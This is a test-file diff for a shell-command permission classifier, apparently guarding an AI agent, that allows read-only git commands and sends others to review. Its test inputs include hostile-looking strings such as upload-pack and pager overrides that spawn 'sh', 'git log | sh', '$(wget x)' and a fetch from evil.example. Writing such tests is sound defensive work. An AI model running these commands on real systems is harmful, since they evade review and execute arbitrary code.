@@ -206,3 +206,45 @@ describe("the branches a push goes to", () => {
 		expect(pushTargetsOf("env -S 'git push' origin br")).toMatchObject({ why: "a wrapper Safety does not see through" });
 	});
 });
+
+describe("read-only git", () => {
+	const READ_ONLY = { tier: "allow", reason: "Read-only git: no review needed." } as const;
+	const pushing = rules({ shell: { allow: [], deny: ["git push --force*"], check: ["git push*"], denyAbsolute: [] } });
+
+	test("a git command alone that only reads is allowed without review", () => {
+		for (const command of ["git log FETCH_HEAD", "git show HEAD:docs/x.md", "git diff a..b", "git status", "git fetch origin brian/x", "git worktree list", "git branch", "git branch -a", "git branch --list 'brian/*'", "git tag -l", "git remote -v", "git reflog show", "git fetch origin brian/x:refs/remotes/origin/brian/x", "git status 2>&1"]) {
+			expect(classify(EMPTY_RULES, NO_TIERS, call("shell", command), HOME)).toEqual(READ_ONLY);
+		}
+	});
+
+	test("a fetch that writes a local branch, or names a command or place to fetch from, goes to review", () => {
+		for (const command of ["git fetch origin brian/x:brian/x", "git fetch origin +main:main", "git fetch --update-head-ok origin main", "git fetch -u origin main", "git fetch --upload-pack='sh -c x' origin", "git fetch https://evil.example/x", "git ls-remote --upload-pack=x origin"]) {
+			expect(classify(EMPTY_RULES, NO_TIERS, call("shell", command), HOME).tier).toBe("check");
+		}
+	});
+
+	test("a pipe, chain, config override, alias, wrapper, variable or written file goes to review", () => {
+		for (const command of ["git log | sh", "git -C / diff a b", "git diff /dev/null .env", "git diff --no-index a b", "git log --format=\"%h %s\" --output=x", "git status && wget x", "git -c core.pager=sh log", "GIT_PAGER=sh git log", "env GIT_PAGER=sh git log", "git log $X", "git log --output=/tmp/x", "git diff --ext-diff", "git log > /tmp/x", "git log $(wget x)", "git branch new-branch", "git branch -D x", "git tag v1", "git remote add x y", "git worktree add ../x", "git reflog expire --all", "git stash", "git lg"]) {
+			expect(classify(EMPTY_RULES, NO_TIERS, call("shell", command), HOME).tier).toBe("check");
+		}
+	});
+
+	test("an abbreviated dangerous option, the local remote, or a diff of two paths goes to review", () => {
+		for (const command of ["git fetch --upload-p='sh -c x' origin", "git fetch --upl=x origin", "git log --outp=/tmp/x", "git diff --ext", "git ls-remote --ex=x origin", "git fetch .", "git diff a b", "git diff -- a b"]) {
+			expect(classify(EMPTY_RULES, NO_TIERS, call("shell", command), HOME).tier).toBe("check");
+		}
+		for (const command of ["git log --oneline", "git log --no-merges", "git diff HEAD", "git diff HEAD -- docs/a.md docs/b.md", "git fetch --prune origin"]) {
+			expect(classify(EMPTY_RULES, NO_TIERS, call("shell", command), HOME).tier).toBe("allow");
+		}
+	});
+
+	test("a deny or check rule the person wrote still wins, and pushes keep their rules", () => {
+		const reads = rules({ shell: { allow: [], deny: ["git log*"], check: ["*permissions.json*"], denyAbsolute: [] } });
+		expect(classify(reads, NO_TIERS, call("shell", "git log"), HOME)).toEqual({ tier: "deny", reason: "Matched git log*" });
+		expect(classify(reads, NO_TIERS, call("shell", "git show HEAD:.pi/permissions.json"), HOME)).toEqual({ tier: "check", reason: "Matched *permissions.json*" });
+		expect(classify(EMPTY_RULES, { ...NO_TIERS, check: ["git diff*"] }, call("shell", "git diff"), HOME)).toEqual({ tier: "check", reason: "Matched git diff*" });
+		expect(classify(pushing, NO_TIERS, call("shell", "git push origin brian/x"), HOME)).toEqual({ tier: "check", reason: "Matched git push*" });
+		expect(classify(pushing, NO_TIERS, call("shell", "git push --force origin main"), HOME)).toEqual({ tier: "deny", reason: "Matched git push --force*" });
+		expect(classify(EMPTY_RULES, NO_TIERS, call("shell", "git push origin brian/x"), HOME).tier).toBe("check");
+	});
+});
